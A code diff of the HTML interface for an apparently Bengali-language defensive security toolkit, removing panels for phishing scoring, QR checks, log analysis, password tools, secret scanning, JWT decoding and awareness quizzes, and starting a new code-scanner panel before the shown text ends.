-              <svg class="w-14 h-14 -rotate-90" viewBox="0 0 56 56">
-                <circle cx="28" cy="28" r="23" stroke="rgba(148,163,184,0.2)" stroke-width="5" fill="none" />
-                <circle id="phish-ring" cx="28" cy="28" r="23" stroke="var(--primary)" stroke-width="5" stroke-linecap="round" stroke-dasharray="144.51" stroke-dashoffset="144.51" fill="none" />
-              </svg>
-              <div>
-                <div class="flex items-center gap-2">
-                  <span id="phish-badge" class="badge-info px-2.5 py-0.5 rounded-full text-xs font-semibold">স্কোর</span>
-                  <span class="text-xs font-bold">ঝুঁকি স্কোর: <span id="phish-score">০</span>/১০০</span>
-                </div>
-                <div id="phish-verdict-title" class="text-sm font-bold mt-1"></div>
-                <div id="phish-target" class="text-xs text-[var(--muted-foreground)] mono-scroll break-all mt-0.5"></div>
-              </div>
-            </div>
-          </div>
-
-          <ul id="phish-reasons" class="space-y-2 text-xs"></ul>
-
-          <div id="phish-embedded-urls-wrap" class="hidden space-y-2">
-            <div class="text-xs font-semibold">মেসেজে পাওয়া লিংকসমূহ:</div>
-            <div id="phish-embedded-urls" class="space-y-1.5 text-xs"></div>
-          </div>
-
-          <div id="phish-advice" class="sub-surface rounded-xl p-3.5 text-xs space-y-1"></div>
-        </div>
-
-        <div id="phish-history-wrap" class="hidden card-surface rounded-2xl p-5 space-y-3">
-          <div class="flex items-center justify-between">
-            <h3 class="text-sm font-bold">সাম্প্রতিক স্ক্যান হিস্ট্রি</h3>
-            <button id="phish-history-clear" type="button" class="btn-secondary rounded-lg px-2.5 py-1 text-xs">হিস্ট্রি মুছুন</button>
-          </div>
-          <div id="phish-history-list" class="space-y-2 text-xs"></div>
-        </div>
-      </section>
-
-      <!-- Module: Front/Back Camera & Image QR Code Scanner -->
-      <section id="panel-qr" class="hidden space-y-5 panel-anim">
-        <div class="grid lg:grid-cols-2 gap-4">
-          <div class="card-surface rounded-2xl p-5 space-y-4">
-            <div class="flex flex-wrap items-center justify-between gap-2">
-              <h2 class="text-base font-bold">📷 ক্যামেরা ও ছবি থেকে QR স্ক্যানার</h2>
-              <div class="flex flex-wrap gap-2 text-xs">
-                <button id="qr-start-cam-btn" type="button" class="btn-primary rounded-lg px-3 py-1.5 font-semibold">ক্যামেরা চালু</button>
-                <button id="qr-switch-cam-btn" type="button" class="btn-secondary rounded-lg px-3 py-1.5 font-semibold">🔄 ফ্রন্ট/ব্যাক</button>
-                <button id="qr-stop-cam-btn" type="button" class="btn-secondary rounded-lg px-3 py-1.5 font-semibold">বন্ধ করুন</button>
-                <label class="btn-secondary rounded-lg px-3 py-1.5 font-semibold cursor-pointer">
-                  QR ছবি আপলোড
-                  <input id="qr-img-input" type="file" accept="image/*" class="hidden" />
-                </label>
-              </div>
-            </div>
-
-            <div class="sub-surface rounded-xl overflow-hidden aspect-video flex items-center justify-center relative">
-              <video id="qr-video" class="w-full h-full object-cover hidden" playsinline muted></video>
-              <div id="qr-cam-placeholder" class="text-xs text-[var(--muted-foreground)] p-4 text-center space-y-1">
-                <div>ক্যামেরা চালু করলে QR কোড ধরে সরাসরি রিড করা যাবে অথবা ছবি আপলোড করতে পারেন।</div>
-                <div>বর্তমান ক্যামেরা মোড: <strong id="qr-facing-label">ব্যাক (environment)</strong></div>
-              </div>
-            </div>
-
-            <div class="flex gap-2">
-              <input id="qr-manual-input" type="text" placeholder="QR থেকে পাওয়া URL, WIFI:, otpauth: বা টেক্সট পেস্ট করুন..." class="flex-1 rounded-lg px-3 py-2 text-xs sub-surface" />
-              <button id="qr-check-btn" type="button" class="btn-primary rounded-lg px-3.5 py-2 text-xs font-semibold">ডেটা চেক</button>
-            </div>
-          </div>
-
-          <div class="card-surface rounded-2xl p-5 space-y-3.5">
-            <h3 class="text-base font-bold">QR পেলোড ধরন ও নিরাপত্তা ফলাফল</h3>
-            <div id="qr-result-box" class="sub-surface rounded-xl p-4 text-xs space-y-2.5">
-              <div class="text-[var(--muted-foreground)]">এখনো কোনো QR কোড স্ক্যান বা চেক করা হয়নি।</div>
-            </div>
-            <div class="space-y-2 text-xs">
-              <div class="font-bold">সাম্প্রতিক QR স্ক্যান হিস্ট্রি</div>
-              <div id="qr-history-list" class="space-y-1.5 text-[var(--muted-foreground)]">কোনো QR হিস্ট্রি নেই।</div>
-            </div>
-          </div>
-        </div>
-      </section>
-
-      <!-- Module 2: Security Log Monitor & Historical Attack Signatures -->
-      <section id="panel-logs" class="hidden space-y-5 panel-anim">
-        <div class="card-surface rounded-2xl p-5 space-y-4">
-          <div class="flex flex-wrap items-center justify-between gap-2">
-            <h2 id="logs-heading" class="text-base font-bold">সিকিউরিটি লগ, ঐতিহাসিক হ্যাকিং প্যাটার্ন ও ফায়ারওয়াল রুল</h2>
-            <div class="flex flex-wrap gap-1.5 text-xs">
-              <button type="button" data-sample-log="mixed" class="btn-secondary rounded-lg px-2.5 py-1">নমুনা: Multi-Attack</button>
-              <button type="button" data-sample-log="historical" class="btn-secondary rounded-lg px-2.5 py-1">নমুনা: Log4j / SMB / Ransomware</button>
-              <button type="button" data-sample-log="ssh" class="btn-secondary rounded-lg px-2.5 py-1">নমুনা: SSH Brute-Force</button>
-              <button type="button" data-sample-log="clean" class="btn-secondary rounded-lg px-2.5 py-1">নমুনা: Clean Log</button>
-              <label class="btn-secondary rounded-lg px-2.5 py-1 cursor-pointer">
-                ফাইল আপলোড
-                <input id="log-file-input" type="file" accept="*/*" class="hidden" />
-              </label>
-              <button id="log-gdrive-btn" type="button" class="btn-secondary rounded-lg px-2.5 py-1 font-semibold">Google Drive</button>
-            </div>
-          </div>
-
-          <div id="gdrive-config-box" class="hidden sub-surface rounded-xl p-3.5 space-y-2.5 text-xs">
-            <div class="font-semibold">Google Drive ফাইল অ্যাক্সেস কনফিগ</div>
-            <div class="grid sm:grid-cols-2 gap-2">
-              <input id="gdrive-api-key" type="text" placeholder="Google API Key (ঐচ্ছিক)" class="rounded-lg px-2.5 py-1.5 sub-surface" />
-              <input id="gdrive-file-id" type="text" placeholder="Drive File ID বা Public Link (ঐচ্ছিক)" class="rounded-lg px-2.5 py-1.5 sub-surface" />
-            </div>
-            <div class="flex flex-wrap gap-2">
-              <button id="gdrive-save-btn" type="button" class="btn-primary rounded-lg px-3 py-1 font-semibold">কনফিগ সংরক্ষণ ও চেষ্টা</button>
-              <button id="gdrive-fallback-file-btn" type="button" class="btn-secondary rounded-lg px-3 py-1 font-semibold">লোকাল ফাইল বাছুন</button>
-            </div>
-          </div>
-
-          <textarea id="log-input" rows="5" placeholder="Web/Auth/Cloud/JSON লগ লাইন বা ঐতিহাসিক হ্যাকিং ট্রেস এখানে পেস্ট করুন..." class="w-full rounded-lg p-3 text-xs mono-scroll sub-surface"></textarea>
-
-          <div class="flex flex-wrap items-center justify-between gap-2">
-            <button id="log-analyze-btn" type="button" class="btn-primary rounded-lg px-4 py-2 text-xs font-semibold">লগ বিশ্লেষণ করুন</button>
-            <div class="flex flex-wrap gap-2">
-              <button id="log-export-btn" type="button" class="hidden btn-secondary rounded-lg px-3 py-1.5 text-xs font-semibold">CSV রিপোর্ট এক্সপোর্ট</button>
-              <button id="log-export-json-btn" type="button" class="hidden btn-secondary rounded-lg px-3 py-1.5 text-xs font-semibold">JSON রিপোর্ট এক্সপোর্ট</button>
-            </div>
-          </div>
-        </div>
-
-        <div id="log-results" class="hidden space-y-5">
-          <div class="grid grid-cols-2 lg:grid-cols-4 gap-3">
-            <div class="card-surface rounded-xl p-3.5"><div class="text-xs text-[var(--muted-foreground)]">মোট লাইন</div><div id="log-kpi-total" class="text-lg font-bold mt-1">০</div></div>
-            <div class="card-surface rounded-xl p-3.5"><div class="text-xs text-[var(--muted-foreground)]">সন্দেহজনক ইভেন্ট</div><div id="log-kpi-threats" class="text-lg font-bold mt-1">০</div></div>
-            <div class="card-surface rounded-xl p-3.5"><div class="text-xs text-[var(--muted-foreground)]">উচ্চ/ক্রিটিক্যাল</div><div id="log-kpi-critical" class="text-lg font-bold mt-1">০</div></div>
-            <div class="card-surface rounded-xl p-3.5"><div class="text-xs text-[var(--muted-foreground)]">চিহ্নিত IP</div><div id="log-kpi-ips" class="text-lg font-bold mt-1">০</div></div>
-          </div>
-
-          <div class="grid lg:grid-cols-2 gap-4">
-            <div class="card-surface rounded-2xl p-4 space-y-3">
-              <h3 class="text-sm font-bold">আক্রমণের ধরন অনুযায়ী বিতরণ</h3>
-              <div id="log-chart" class="space-y-2.5 text-xs"></div>
-            </div>
-
-            <div class="card-surface rounded-2xl p-4 space-y-3">
-              <div class="flex flex-wrap items-center justify-between gap-2">
-                <h3 class="text-sm font-bold">ফায়ারওয়াল ব্লক রুল</h3>
-                <div class="flex items-center gap-2 text-xs">
-                  <select id="log-fw-format" class="sub-surface rounded-lg px-2 py-1">
-                    <option value="iptables">iptables / ip6tables</option>
-                    <option value="ufw">UFW</option>
-                    <option value="nginx">Nginx deny</option>
-                  </select>
-                  <button id="log-copy-bulk-btn" type="button" class="btn-secondary rounded-lg px-2.5 py-1 font-semibold">সব কপি</button>
-                </div>
-              </div>
-              <div class="overflow-x-auto">
-                <table class="w-full text-xs text-left">
-                  <thead>
-                    <tr class="border-b border-[var(--border)] text-[var(--muted-foreground)]">
-                      <th class="py-1.5 pr-3">IP</th>
-                      <th class="py-1.5 pr-3">হিট</th>
-                      <th class="py-1.5 pr-3">ধরন</th>
-                      <th class="py-1.5 text-right">রুল</th>
-                    </tr>
-                  </thead>
-                  <tbody id="log-ip-tbody"></tbody>
-                </table>
-              </div>
-            </div>
-          </div>
-
-          <div class="card-surface rounded-2xl p-4 space-y-3">
-            <div class="flex flex-wrap items-center justify-between gap-2 text-xs">
-              <h3 class="text-sm font-bold">ডিটেক্টেড ইভেন্টসমূহ</h3>
-              <div class="flex flex-wrap gap-2">
-                <select id="log-filter-sev" class="sub-surface rounded-lg px-2.5 py-1">
-                  <option value="all">সব মাত্রা</option>
-                  <option value="critical">ক্রিটিক্যাল</option>
-                  <option value="high">উচ্চ</option>
-                  <option value="medium">মাঝারি</option>
-                </select>
-                <input id="log-filter-q" type="text" placeholder="IP, ধরন বা টেক্সট খুঁজুন..." class="sub-surface rounded-lg px-2.5 py-1" />
-              </div>
-            </div>
-            <div class="overflow-x-auto">
-              <table class="w-full text-xs text-left">
-                <thead>
-                  <tr class="border-b border-[var(--border)] text-[var(--muted-foreground)]">
-                    <th class="py-1.5 pr-3">লাইন</th>
-                    <th class="py-1.5 pr-3">মাত্রা</th>
-                    <th class="py-1.5 pr-3">ধরন</th>
-                    <th class="py-1.5 pr-3">IP</th>
-                    <th class="py-1.5">লগ বিবরণ</th>
-                  </tr>
-                </thead>
-                <tbody id="log-events-tbody"></tbody>
-              </table>
-            </div>
-          </div>
-        </div>
-      </section>
-
-      <!-- Module 3: Code Guard, File Hash Calculator & Secret Leak Scanner -->
-      <section id="panel-guard" class="hidden space-y-5 panel-anim">
-        <div class="grid lg:grid-cols-2 gap-4">
-          <div class="card-surface rounded-2xl p-5 space-y-3.5">
-            <h2 class="text-base font-bold">পাসওয়ার্ড শক্তি ও SHA-256 বিশ্লেষক</h2>
-            <div class="flex gap-2">
-              <input id="pw-input" type="password" placeholder="পরীক্ষার জন্য পাসওয়ার্ড লিখুন..." class="flex-1 rounded-lg px-3 py-2 text-sm sub-surface" />
-              <button id="pw-toggle-vis" type="button" class="btn-secondary rounded-lg px-3 py-2 text-xs font-semibold">দেখান</button>
-            </div>
-            <div class="flex items-center justify-between text-xs">
-              <span id="pw-strength-label" class="font-bold">কোনো পাসওয়ার্ড দেওয়া হয়নি</span>
-              <span>এন্ট্রপি: <strong id="pw-entropy">0</strong> bits</span>
-            </div>
-            <div class="w-full h-2 rounded-full progress-track overflow-hidden">
-              <div id="pw-meter-bar" class="h-full rounded-full transition-all" style="width:0%"></div>
-            </div>
-            <div class="grid grid-cols-2 gap-2 text-xs sub-surface rounded-xl p-3">
-              <div>দ্রুত ক্র্যাক (10B/s): <strong id="pw-crack-fast">—</strong></div>
-              <div>ধীর ক্র্যাক (100/s): <strong id="pw-crack-slow">—</strong></div>
-            </div>
-            <ul id="pw-checks" class="space-y-1 text-xs"></ul>
-            <div class="sub-surface rounded-xl p-3 text-xs">
-              <div class="text-[var(--muted-foreground)] mb-1">SHA-256 Hash:</div>
-              <div id="pw-sha256" class="mono-scroll break-all">—</div>
-            </div>
-          </div>
-
-          <div class="card-surface rounded-2xl p-5 space-y-3.5">
-            <div class="flex items-center justify-between">
-              <h2 class="text-base font-bold">নিরাপদ পাসওয়ার্ড, পাসফ্রেজ ও PIN জেনারেটর</h2>
-              <div class="flex gap-1 text-xs">
-                <button id="gen-mode-rand" type="button" class="btn-primary rounded-lg px-2.5 py-1 font-semibold">র‍্যান্ডম</button>
-                <button id="gen-mode-phrase" type="button" class="btn-secondary rounded-lg px-2.5 py-1 font-semibold">পাসফ্রেজ</button>
-                <button id="gen-mode-pin" type="button" class="btn-secondary rounded-lg px-2.5 py-1 font-semibold">PIN</button>
-              </div>
-            </div>
-
-            <div class="sub-surface rounded-xl p-3 flex items-center justify-between gap-2">
-              <span id="gen-output" class="mono-scroll break-all text-sm font-semibold"></span>
-              <button id="gen-run-btn" type="button" class="btn-secondary rounded-lg px-2.5 py-1 text-xs font-semibold">নতুন</button>
-            </div>
-
-            <div id="gen-rand-opts" class="space-y-2.5 text-xs">
-              <div class="flex items-center justify-between">
-                <span>দৈর্ঘ্য: <strong id="gen-len-val">16</strong></span>
-                <input id="gen-len" type="range" min="8" max="32" value="16" class="w-40" />
-              </div>
-              <div class="grid grid-cols-2 gap-2">
-                <label class="flex items-center gap-1.5"><input id="gen-upper" type="checkbox" checked /> A-Z</label>
-                <label class="flex items-center gap-1.5"><input id="gen-lower" type="checkbox" checked /> a-z</label>
-                <label class="flex items-center gap-1.5"><input id="gen-num" type="checkbox" checked /> 0-9</label>
-                <label class="flex items-center gap-1.5"><input id="gen-sym" type="checkbox" checked /> চিহ্ন (!@#)</label>
-              </div>
-              <label class="flex items-center gap-1.5"><input id="gen-ambig" type="checkbox" /> অস্পষ্ট অক্ষর বাদ (0/O, 1/l/I)</label>
-            </div>
-
-            <div id="gen-phrase-opts" class="hidden space-y-2.5 text-xs">
-              <div class="flex items-center justify-between">
-                <span>শব্দ সংখ্যা: <strong id="gen-words-val">4</strong></span>
-                <input id="gen-words" type="range" min="3" max="7" value="4" class="w-40" />
-              </div>
-              <label class="flex items-center gap-1.5"><input id="gen-phrase-num" type="checkbox" checked /> শেষে সংখ্যা ও চিহ্ন যুক্ত করুন</label>
-            </div>
-
-            <div id="gen-pin-opts" class="hidden space-y-2.5 text-xs">
-              <div class="flex items-center justify-between">
-                <span>PIN দৈর্ঘ্য: <strong id="gen-pin-len-val">6</strong></span>
-                <input id="gen-pin-len" type="range" min="4" max="12" value="6" class="w-40" />
-              </div>
-            </div>
-
-            <div class="flex flex-wrap gap-2 text-xs">
-              <button id="gen-copy-btn" type="button" class="btn-primary rounded-lg px-3 py-1.5 font-semibold">কপি</button>
-              <button id="gen-test-btn" type="button" class="btn-secondary rounded-lg px-3 py-1.5 font-semibold">শক্তি যাচাই</button>
-              <button id="gen-bulk-btn" type="button" class="btn-secondary rounded-lg px-3 py-1.5 font-semibold">৫টি একসাথে</button>
-            </div>
-            <div id="gen-bulk-list" class="hidden space-y-1.5 text-xs"></div>
-          </div>
-        </div>
-
-        <!-- v5.0: Local File Hash Calculator & Secret Leak Scanner -->
-        <div class="grid lg:grid-cols-2 gap-4">
-          <div class="card-surface rounded-2xl p-5 space-y-3 text-xs">
-            <h2 class="text-base font-bold">📁 লোকাল ফাইল SHA-256 ও SHA-1 হ্যাশ ক্যালকুলেটর</h2>
-            <p class="text-[var(--muted-foreground)]">ফাইল ব্রাউজারের বাইরে আপলোড হয় না; লোকালি হ্যাশ হিসাব করে ইন্টিগ্রিটি যাচাই করতে পারবেন।</p>
-            <label class="btn-primary rounded-lg px-3.5 py-2 font-semibold inline-block cursor-pointer">
-              ফাইল নির্বাচন করুন
-              <input id="file-hash-input" type="file" class="hidden" />
-            </label>
-            <div id="file-hash-result" class="sub-surface rounded-xl p-3 space-y-2">
-              <div class="text-[var(--muted-foreground)]">এখনো কোনো ফাইল নির্বাচন করা হয়নি।</div>
-            </div>
-          </div>
-
-          <div class="card-surface rounded-2xl p-5 space-y-3 text-xs">
-            <div class="flex items-center justify-between gap-2">
-              <h2 class="text-base font-bold">🔑 .env ও সিক্রেট লিক স্ক্যানার</h2>
-              <button id="secret-sample-btn" type="button" class="btn-secondary rounded-lg px-2.5 py-1">নমুনা .env</button>
-            </div>
-            <textarea id="secret-input" rows="3" placeholder="API Key, Token, Private Key বা .env লাইন পেস্ট করুন..." class="w-full rounded-lg p-2.5 mono-scroll sub-surface"></textarea>
-            <button id="secret-scan-btn" type="button" class="btn-primary rounded-lg px-3.5 py-1.5 font-semibold">সিক্রেট স্ক্যান করুন</button>
-            <div id="secret-results" class="hidden space-y-1.5"></div>
-          </div>
-        </div>
-
-        <div class="card-surface rounded-2xl p-5 space-y-3.5">
-          <div class="flex flex-wrap items-center justify-between gap-2">
-            <h2 class="text-base font-bold">মাল্টি-ল্যাঙ্গুয়েজ কোড গার্ড + CWE ও নিরাপদ কোড উদাহরণ</h2>
-            <div class="flex flex-wrap items-center gap-2 text-xs">
-              <select id="code-lang-select" class="sub-surface rounded-lg px-2.5 py-1 font-semibold">
-                <option value="all">সব ভাষা (All)</option>
-                <option value="c">C / C++</option>
-                <option value="python">Python</option>
-                <option value="web">JS / SQL / Config</option>
-              </select>
-              <label class="btn-secondary rounded-lg px-2.5 py-1 cursor-pointer">
-                ফাইল লোড
-                <input id="code-file-input" type="file" accept="*/*" class="hidden" />
-              </label>
-              <button type="button" data-code-sample="cpp" class="btn-secondary rounded-lg px-2.5 py-1">C/C++ নমুনা</button>
-              <button type="button" data-code-sample="py" class="btn-secondary rounded-lg px-2.5 py-1">Python নমুনা</button>
-              <button id="code-scan-btn" type="button" class="btn-primary rounded-lg px-3 py-1 font-semibold">কোড স্ক্যান</button>
-              <button id="code-export-json-btn" type="button" class="hidden btn-secondary rounded-lg px-2.5 py-1 font-semibold">JSON রিপোর্ট</button>
-            </div>
-          </div>
-          <textarea id="code-input" rows="6" placeholder="C, C++, Python, JavaScript, SQL বা কনফিগ কোড এখানে পেস্ট করুন..." class="w-full rounded-lg p-3 text-xs mono-scroll sub-surface"></textarea>
-          <div id="code-results" class="hidden space-y-2.5"></div>
-        </div>
-      </section>
-
-      <!-- Module 4: IOC Extractor, JWT Decoder, HTTP Headers & Network/Wi-Fi Audit -->
-      <section id="panel-intel" class="hidden space-y-5 panel-anim">
-        <div class="grid lg:grid-cols-2 gap-4">
-          <div class="card-surface rounded-2xl p-5 space-y-3.5">
-            <div class="flex items-center justify-between gap-2">
-              <h2 class="text-base font-bold">IOC (IP / Domain / URL / Hash) এক্সট্র্যাক্টর</h2>
-              <button id="ioc-sample-btn" type="button" class="btn-secondary rounded-lg px-2.5 py-1 text-xs">নমুনা</button>
-            </div>
-            <textarea id="ioc-input" rows="4" placeholder="লগ, রিপোর্ট বা টেক্সট পেস্ট করুন..." class="w-full rounded-lg p-3 text-xs mono-scroll sub-surface"></textarea>
-            <div class="flex gap-2 text-xs">
-              <button id="ioc-extract-btn" type="button" class="btn-primary rounded-lg px-3.5 py-1.5 font-semibold">IOC বের করুন</button>
-              <button id="ioc-copy-btn" type="button" class="btn-secondary rounded-lg px-3.5 py-1.5 font-semibold">JSON কপি</button>
-            </div>
-            <div id="ioc-results" class="hidden space-y-2.5 text-xs"></div>
-          </div>
-
-          <div class="card-surface rounded-2xl p-5 space-y-3.5">
-            <div class="flex items-center justify-between gap-2">
-              <h2 class="text-base font-bold">JWT টোকেন ডিকোডার ও রিস্ক চেকার</h2>
-              <button id="jwt-sample-btn" type="button" class="btn-secondary rounded-lg px-2.5 py-1 text-xs">নমুনা JWT</button>
-            </div>
-            <textarea id="jwt-input" rows="3" placeholder="eyJhbGciOi... ফরম্যাটের JWT টোকেন পেস্ট করুন..." class="w-full rounded-lg p-2.5 text-xs mono-scroll sub-surface"></textarea>
-            <div class="flex gap-2 text-xs">
-              <button id="jwt-decode-btn" type="button" class="btn-primary rounded-lg px-3.5 py-1.5 font-semibold">JWT ডিকোড</button>
-            </div>
-            <div id="jwt-results" class="hidden space-y-2 text-xs"></div>
-          </div>
-        </div>
-
-        <!-- v5.0: Network & Wi-Fi Risk Self-Check -->
-        <div class="card-surface rounded-2xl p-5 space-y-3 text-xs">
-          <h2 class="text-base font-bold">📡 নেটওয়ার্ক ও Wi-Fi নিরাপত্তা চেকার</h2>
-          <div class="grid sm:grid-cols-2 lg:grid-cols-4 gap-2.5">
-            <label class="sub-surface rounded-lg p-2.5 flex items-center gap-2 cursor-pointer"><input id="net-chk-open" type="checkbox" /> ওপেন / পাসওয়ার্ডহীন Wi-Fi</label>
-            <label class="sub-surface rounded-lg p-2.5 flex items-center gap-2 cursor-pointer"><input id="net-chk-wep" type="checkbox" /> দুর্বল WEP / TKIP এনক্রিপশন</label>
-            <label class="sub-surface rounded-lg p-2.5 flex items-center gap-2 cursor-pointer"><input id="net-chk-portal" type="checkbox" /> অপরিচিত ক্যাপটিভ পোর্টাল</label>
-            <label class="sub-surface rounded-lg p-2.5 flex items-center gap-2 cursor-pointer"><input id="net-chk-https" type="checkbox" checked /> HTTPS / DNS-over-HTTPS সক্রিয়</label>
-          </div>
-          <div id="net-risk-summary" class="sub-surface rounded-xl p-3 font-semibold">নেটওয়ার্ক ঝুঁকি: কম — বর্তমান সেশন প্রোটোকল: <span id="net-proto-val" class="mono-scroll"></span></div>
-        </div>
-
-        <div class="card-surface rounded-2xl p-5 space-y-3.5">
-          <div class="flex flex-wrap items-center justify-between gap-2">
-            <h2 class="text-base font-bold">HTTP Security Headers ও CSP অডিটর</h2>
-            <div class="flex gap-2 text-xs">
-              <button id="hdr-sample-weak" type="button" class="btn-secondary rounded-lg px-2.5 py-1">নমুনা: দুর্বল হেডার</button>
-              <button id="hdr-sample-strong" type="button" class="btn-secondary rounded-lg px-2.5 py-1">নমুনা: শক্তিশালী হেডার</button>
-            </div>
-          </div>
-          <textarea id="hdr-input" rows="5" placeholder="HTTP রেসপন্স হেডার (Header-Name: value) লাইন বাই লাইন পেস্ট করুন..." class="w-full rounded-lg p-3 text-xs mono-scroll sub-surface"></textarea>
-          <button id="hdr-audit-btn" type="button" class="btn-primary rounded-lg px-4 py-2 text-xs font-semibold">হেডার অডিট করুন</button>
-          <div id="hdr-results" class="hidden space-y-2.5 text-xs"></div>
-        </div>
-      </section>
-
-      <!-- Module: Context-Aware AI Support Agent & Priority/Status Tickets -->
-      <section id="panel-agent" class="hidden space-y-5 panel-anim">
-        <div class="grid lg:grid-cols-3 gap-4">
-          <div class="lg:col-span-2 card-surface rounded-2xl p-5 space-y-4">
-            <div class="flex flex-wrap items-center justify-between gap-2">
-              <h2 class="text-base font-bold">🤖 AI সাপোর্ট এজেন্ট (সেশন-সচেতন)</h2>
-              <button id="agent-clear-chat" type="button" class="btn-secondary rounded-lg px-2.5 py-1 text-xs">চ্যাট রিসেট</button>
-            </div>
-
-            <div class="flex flex-wrap gap-1.5 text-xs">
-              <button type="button" data-agent-q="ক্যামেরা ফ্রন্ট/ব্যাক বা QR সমস্যা হচ্ছে" class="btn-secondary rounded-lg px-2.5 py-1">📷 ক্যামেরা/QR</button>
-              <button type="button" data-agent-q="OTP বা Resend বাটন নিয়ে সাহায্য চাই" class="btn-secondary rounded-lg px-2.5 py-1">📱 OTP/Resend</button>
-              <button type="button" data-agent-q="বর্তমান সিকিউরিটি স্ট্যাটাস ও সারসংক্ষেপ দিন" class="btn-secondary rounded-lg px-2.5 py-1">📊 স্ট্যাটাস চেক</button>
-              <button type="button" data-agent-q="ইনসিডেন্ট প্লেবুক ও রিপোর্ট কীভাবে নেব?" class="btn-secondary rounded-lg px-2.5 py-1">🚨 ইনসিডেন্ট গাইড</button>
-            </div>
-
-            <div id="agent-chat-log" class="sub-surface rounded-xl p-3.5 h-72 overflow-y-auto space-y-3 text-xs"></div>
-
-            <div class="flex gap-2">
-              <input id="agent-chat-input" type="text" placeholder="অ্যাপ চালাতে বা কোনো টুল নিয়ে আপনার সমস্যা বা অভিযোগ লিখুন..." class="flex-1 rounded-lg px-3 py-2 text-xs sub-surface" />
-              <button id="agent-chat-send" type="button" class="btn-primary rounded-lg px-4 py-2 text-xs font-semibold">পাঠান</button>
-            </div>
-          </div>
-
-          <div class="card-surface rounded-2xl p-5 space-y-3.5">
-            <div class="flex items-center justify-between gap-2">
-              <h3 class="text-base font-bold">অভিযোগ ও সাপোর্ট টিকিট</h3>
-              <select id="ticket-filter-status" class="sub-surface rounded-lg px-2 py-1 text-xs">
-                <option value="all">সব স্ট্যাটাস</option>
-                <option value="Open">Open</option>
-                <option value="In Progress">In Progress</option>
-                <option value="Resolved">Resolved</option>
-              </select>
-            </div>
-            <input id="ticket-title" type="text" placeholder="সমস্যার শিরোনাম..." class="w-full rounded-lg px-3 py-2 text-xs sub-surface" />
-            <div class="flex gap-2 text-xs">
-              <select id="ticket-priority" class="sub-surface rounded-lg px-2.5 py-1.5 flex-1">
-                <option value="Medium">Priority: Medium</option>
-                <option value="High">Priority: High</option>
-                <option value="Low">Priority: Low</option>
-              </select>
-            </div>
-            <textarea id="ticket-desc" rows="3" placeholder="বিস্তারিত অভিযোগ লিখুন (ড্রাফট ও ডায়াগনস্টিক তথ্য স্বয়ংক্রিয়ভাবে যুক্ত হবে)..." class="w-full rounded-lg p-3 text-xs sub-surface"></textarea>
-            <div class="flex gap-2 text-xs">
-              <button id="ticket-submit-btn" type="button" class="btn-primary rounded-lg px-3.5 py-2 font-semibold">অভিযোগ জমা দিন</button>
-              <button id="ticket-export-btn" type="button" class="btn-secondary rounded-lg px-3.5 py-2 font-semibold">JSON</button>
-            </div>
-            <div id="ticket-list" class="space-y-2 text-xs max-h-52 overflow-y-auto"></div>
-          </div>
-        </div>
-      </section>
-
-      <!-- Module 5: Checklist, Quiz & Incident Response Playbook -->
-      <section id="panel-awareness" class="hidden space-y-5 panel-anim">
-        <div class="grid lg:grid-cols-2 gap-4">
-          <div class="card-surface rounded-2xl p-5 space-y-3.5">
-            <div class="flex items-center justify-between">
-              <h2 class="text-base font-bold">সাইবার সুরক্ষা চেকলিস্ট (<span id="cl-pct-text">০%</span>)</h2>
-              <button id="checklist-reset-btn" type="button" class="btn-secondary rounded-lg px-2.5 py-1 text-xs">রিসেট</button>
-            </div>
-            <div class="w-full h-2 rounded-full progress-track overflow-hidden">
-              <div id="cl-bar" class="h-full rounded-full btn-primary" style="width:0%"></div>
-            </div>
-            <div id="checklist-items" class="space-y-2 text-xs"></div>
-          </div>
-
-          <div class="card-surface rounded-2xl p-5 space-y-4">
-            <div class="flex items-center justify-between">
-              <h2 class="text-base font-bold">প্রতারণা শনাক্তকরণ কুইজ</h2>
-              <span id="quiz-progress" class="badge-info px-2.5 py-0.5 rounded-full text-xs font-semibold">১ / ৮</span>
-            </div>
-
-            <div id="quiz-stage" class="space-y-3.5">
-              <div class="sub-surface rounded-xl p-4 space-y-2">
-                <div id="quiz-channel" class="text-xs font-semibold text-[var(--primary)]"></div>
-                <div id="quiz-prompt" class="text-sm font-medium leading-relaxed"></div>
-              </div>
-              <div class="flex gap-2.5 text-xs">
-                <button id="quiz-btn-safe" type="button" class="flex-1 btn-secondary rounded-lg py-2.5 font-semibold">নিরাপদ</button>
-                <button id="quiz-btn-scam" type="button" class="flex-1 btn-primary rounded-lg py-2.5 font-semibold">প্রতারণা / ঝুঁকি</button>
-              </div>
-              <div id="quiz-feedback" class="hidden"></div>
-              <button id="quiz-next-btn" type="button" class="hidden w-full btn-secondary rounded-lg py-2 text-xs font-semibold">পরবর্তী প্রশ্ন →</button>
-            </div>
-
-            <div id="quiz-done" class="hidden sub-surface rounded-xl p-5 text-center space-y-3">
-              <div class="text-2xl font-bold" id="quiz-final-score"></div>
-              <p class="text-xs text-[var(--muted-foreground)]" id="quiz-final-msg"></p>
-              <button id="quiz-restart-btn" type="button" class="btn-primary rounded-lg px-4 py-2 text-xs font-semibold">আবার খেলুন</button>
-            </div>
-          </div>
-        </div>
-
-        <!-- v5.0: Incident Response Playbook -->
-        <div id="playbook-card" class="card-surface rounded-2xl p-5 space-y-3 text-xs">
-          <div class="flex flex-wrap items-center justify-between gap-2">
-            <h2 class="text-base font-bold">🚨 ধাপভিত্তিক ইনসিডেন্ট রেসপন্স প্লেবুক</h2>
-            <select id="playbook-scenario" class="sub-surface rounded-lg px-2.5 py-1 font-semibold">
-              <option value="account">অ্যাকাউন্ট / OTP হ্যাক সন্দেহ</option>
-              <option value="phishing">ফিশিং লিংক ক্লিক / তথ্য দেওয়া</option>
-              <option value="server">সার্ভার / লগ অনুপ্রবেশ অ্যালার্ট</option>
+    <!-- CODE SECURITY (HTML, C, C++, Python, JS) -->
+    <section id="panel-code" class="hidden space-y-4">
+      <div class="card rounded-2xl p-5 space-y-3">
+        <div class="flex flex-wrap items-center justify-between gap-2">
+          <h2 class="text-lg font-bold">HTML · C · C++ · Python · JavaScript সিকিউরিটি স্ক্যানার</h2>
+          <div class="flex flex-wrap gap-1.5 text-xs">
+            <select id="code-lang" class="inp rounded-lg px-2.5 py-1.5">
+              <option value="auto">Auto Detect</option>
+              <option value="html">HTML</option>
+              <option value="c">C</option>
+              <option value="cpp">C++</option>
+              <option value="python">Python</option>
+              <option value="js">JavaScript</option>
             </select>
+            <button data-cs="c" class="sec px-2.5 py-1.5 rounded-lg">C স্যাম্পল</button>
+            <button data-cs="cpp" class="sec px-2.5 py-1.5 rounded-lg">C++ স্যাম্পল</button>
